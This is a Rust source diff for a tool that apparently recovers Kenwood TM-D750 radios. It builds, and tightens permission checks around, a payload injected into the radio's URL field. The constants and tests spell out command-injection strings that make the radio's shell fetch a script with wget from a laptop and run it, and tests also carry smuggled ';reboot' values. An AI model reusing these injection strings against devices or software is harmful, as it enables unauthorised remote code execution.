@@ -19,6 +19,7 @@
 use std::fmt;
 use std::net::Ipv4Addr;
 
+use kenwood_tmd750::settings::Effect;
 use kenwood_tmd750::{Change, Profile, Setting, Settings};
 use serde::{Deserialize, Serialize};
 
@@ -27,8 +28,11 @@ use crate::error::{Error, Result};
 /// The most bytes that the radio stores for a URL.
 pub const URL_FIELD_LEN: usize = 96;
 
-/// How every payload ends.
-const PAYLOAD_END: &str = ";. /tmp/p";
+/// What a payload has between the probe URL and the address of the laptop.
+const FETCH: &str = ";wget -qO /tmp/p http://";
+
+/// What a payload has after that address.
+const RUN: &str = "/p;. /tmp/p";
 
 /// Whether a byte is printable ASCII, from space to tilde.
 const fn is_printable_ascii(byte: u8) -> bool {
@@ -58,7 +62,7 @@ pub fn build_payload(probe_url: Option<&str>, laptop_ip: Ipv4Addr, port: u16) ->
         )));
     }
     let probe = crate::ssh::shell_quote_always(&probe);
-    let payload = format!("{probe};wget -qO /tmp/p http://{laptop_ip}:{port}/p;. /tmp/p");
+    let payload = format!("{probe}{FETCH}{laptop_ip}:{port}{RUN}");
     validate_payload(&payload)?;
     Ok(payload)
 }
@@ -72,10 +76,28 @@ pub(crate) fn has_web_scheme(url: &str) -> bool {
             .is_some_and(|prefix| prefix.eq_ignore_ascii_case("https://"))
 }
 
-/// Whether a URL is a payload of [`build_payload`], of this run or another one.
+/// Whether a URL is a payload: it fetches `/p` from a laptop and runs it.
+///
+/// That is every one of [`build_payload`], of this run or another one, and one
+/// that was typed by hand without quotes around the probe URL.
 #[must_use]
 pub fn is_payload(url: &str) -> bool {
-    url.starts_with('\'') && url.ends_with(PAYLOAD_END)
+    let laptop = url
+        .rsplit_once(FETCH)
+        .and_then(|(_probe, rest)| rest.strip_suffix(RUN));
+    laptop.is_some_and(|laptop| {
+        let is_of_address = |byte: u8| byte.is_ascii_alphanumeric() || b".-:".contains(&byte);
+        !laptop.is_empty() && laptop.bytes().all(is_of_address)
+    })
+}
+
+/// Whether the radio's shell runs a part of `url` as a command, or could.
+///
+/// The library stores such a text only with a permission, and
+/// [`UrlSlot::change`] gives it to payloads alone.
+pub(crate) fn runs_commands(url: &str) -> bool {
+    let change = Setting::ReflectorHostsUrl.to(url);
+    change.is_ok_and(|change| change.effect() == Some(Effect::RunsShellCommands))
 }
 
 /// The URL of a radio with factory settings. It counts as the original where only
@@ -155,14 +177,21 @@ impl UrlSlot {
         }
     }
 
-    /// The change that stores `url` here, also one that a shell runs a part of.
+    /// The change that stores `url` here.
+    ///
+    /// Only a payload may run shell commands. The library refuses to store any
+    /// other URL that the radio's shell would run a part of.
     ///
     /// # Errors
     ///
     /// Returns [`Error::Value`] when the radio does not take it.
     pub fn change(self, url: &str) -> Result<Change> {
-        let change = self.setting().to(url)?;
-        Ok(change.in_profile(self.profile).allow_shell_commands())
+        let change = self.setting().to(url)?.in_profile(self.profile);
+        Ok(if is_payload(url) {
+            change.allow_shell_commands()
+        } else {
+            change
+        })
     }
 }
 
@@ -230,14 +259,14 @@ fn validate_payload(payload: &str) -> Result<()> {
 mod tests {
     use super::*;
 
-    const LAPTOP: Ipv4Addr = Ipv4Addr::new(192, 168, 88, 15);
+    const LAPTOP: Ipv4Addr = Ipv4Addr::new(198, 51, 100, 15);
 
     #[test]
     fn default_payload_has_the_expected_form() {
         let payload = build_payload(None, LAPTOP, 8000).unwrap();
         assert_eq!(
             payload,
-            "'http://192.168.88.15:8000/x';wget -qO /tmp/p http://192.168.88.15:8000/p;. /tmp/p",
+            "'http://198.51.100.15:8000/x';wget -qO /tmp/p http://198.51.100.15:8000/p;. /tmp/p",
             "default payload"
         );
         assert!(payload.len() <= URL_FIELD_LEN, "payload fits the field");
@@ -259,7 +288,7 @@ mod tests {
         let payload = build_payload(Some("https://example.test/xlx"), LAPTOP, 1234).unwrap();
         assert_eq!(
             payload,
-            "'https://example.test/xlx';wget -qO /tmp/p http://192.168.88.15:1234/p;. /tmp/p",
+            "'https://example.test/xlx';wget -qO /tmp/p http://198.51.100.15:1234/p;. /tmp/p",
             "custom probe URL"
         );
     }
@@ -269,13 +298,13 @@ mod tests {
         let payload = build_payload(Some("https://example.test/a b&c"), LAPTOP, 8000).unwrap();
         assert_eq!(
             payload,
-            "'https://example.test/a b&c';wget -qO /tmp/p http://192.168.88.15:8000/p;. /tmp/p",
+            "'https://example.test/a b&c';wget -qO /tmp/p http://198.51.100.15:8000/p;. /tmp/p",
             "spaces and ampersands stay inside the quotes"
         );
         let payload = build_payload(Some("https://example.test/it's"), LAPTOP, 8000).unwrap();
         assert_eq!(
             payload,
-            "'https://example.test/it'\\''s';wget -qO /tmp/p http://192.168.88.15:8000/p;. /tmp/p",
+            "'https://example.test/it'\\''s';wget -qO /tmp/p http://198.51.100.15:8000/p;. /tmp/p",
             "apostrophes are escaped"
         );
     }
@@ -297,7 +326,7 @@ mod tests {
 
     #[test]
     fn payload_must_fit_and_be_printable() {
-        let suffix = ";wget -qO /tmp/p http://192.168.88.15:8000/p;. /tmp/p";
+        let suffix = ";wget -qO /tmp/p http://198.51.100.15:8000/p;. /tmp/p";
         let room = URL_FIELD_LEN - suffix.len() - 2;
         let prefix = "http://";
         let probe = format!("{prefix}{}", "a".repeat(room - prefix.len()));
@@ -327,9 +356,48 @@ mod tests {
             assert!(is_payload(&payload), "a payload: {payload}");
         }
         let factory = Setting::ReflectorHostsUrl.factory_default().unwrap();
-        for url in ["", factory, "'https://example.test/hosts.txt?a=1&b=2'"] {
+        for url in [
+            "",
+            factory,
+            "'https://example.test/hosts.txt?a=1&b=2'",
+            "http://198.51.100.15:8000/p;. /tmp/p",
+            "'http://a/x';wget -qO /tmp/p http:///p;. /tmp/p",
+            "'http://a/x';wget -qO /tmp/p http://b/p;reboot;. /tmp/p",
+        ] {
             assert!(!is_payload(url), "not a payload: {url:?}");
         }
+    }
+
+    #[test]
+    fn the_payload_of_the_recovery_guide_is_recognized() {
+        let guide = include_str!("../docs/recovery.md");
+        let by_hand = guide.lines().map(str::trim);
+        let by_hand: Vec<&str> = by_hand.filter(|line| line.contains(";wget ")).collect();
+        assert_eq!(by_hand.len(), 1, "the guide has one payload: {by_hand:?}");
+        assert!(is_payload(by_hand[0]), "recognized: {by_hand:?}");
+        let change = Setting::ReflectorHostsUrl.to(by_hand[0]);
+        assert!(change.is_ok(), "the radio takes it: {change:?}");
+    }
+
+    #[test]
+    fn only_a_payload_may_run_commands() {
+        let slot = UrlSlot::new(Profile::Pm1, 1).unwrap();
+        let allowed = |url: &str| {
+            let bare = Setting::ReflectorHostsUrl.to(url).unwrap();
+            slot.change(url).unwrap() != bare.in_profile(Profile::Pm1)
+        };
+        let payload = build_payload(None, LAPTOP, 8000).unwrap();
+        assert!(runs_commands(&payload), "a shell runs a part of a payload");
+        assert!(allowed(&payload), "a payload is allowed");
+        for url in [
+            "'https://example.test/hosts.txt?a=1&b=2'",
+            "http://example.test/x;reboot",
+        ] {
+            assert!(runs_commands(url), "needs the permission: {url}");
+            assert!(!allowed(url), "does not get it: {url}");
+        }
+        assert!(!runs_commands(factory_url()), "a plain URL is one word");
+        assert!(!allowed(factory_url()), "a plain URL needs no permission");
     }
 
     #[test]
